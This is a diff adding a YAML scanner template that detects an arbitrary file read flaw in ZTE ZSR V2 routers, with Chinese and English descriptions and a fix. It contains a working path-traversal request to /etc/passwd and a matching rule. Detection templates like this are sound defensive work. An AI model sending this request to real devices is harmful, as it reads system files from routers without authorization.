@@ -1,0 +1,58 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-zte-zsr-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/css//../../../../../../../../etc/passwd'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 静态资源路径未归一化，穿越读取 /etc/passwd 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: root:x:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ZTE
+Lang: []
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 中兴 ZSR V2 系列多业务路由器 任意文件读取
+    Description: |
+      中兴 ZTE ZSR V2 系列多业务路由器 Web 管理面静态资源路径 /css/ 未做路径归一化，
+      多重 ../ 穿越可读取设备文件系统任意文件。
+      判定依据（文件内容回显）：读取 /etc/passwd，只有响应包含 root:x:0:0 才判定漏洞，误报率低。
+      已知边界：需扫描器按原始路径发送（不做 URL 归一化）；部分固件会归一化导致漏报。
+    Solution: |
+      升级中兴官方固件；Web 服务对路径做归一化与白名单校验。
+  en:
+    Name: ZTE ZSR V2 Series Routers Arbitrary File Read
+    Description: |
+      The static resource path /css/ of ZTE ZSR V2 series routers lacks path normalization;
+      multiple ../ sequences read arbitrary files from the device filesystem.
+      Detection (file content echo): reads /etc/passwd and requires root:x:0:0 in the response.
+      Known limits: the raw path must be sent without URL normalization; firmware that normalizes
+      the path may not be detected.
+    Solution: |
+      Apply official ZTE firmware updates; normalize and whitelist request paths in the web service.
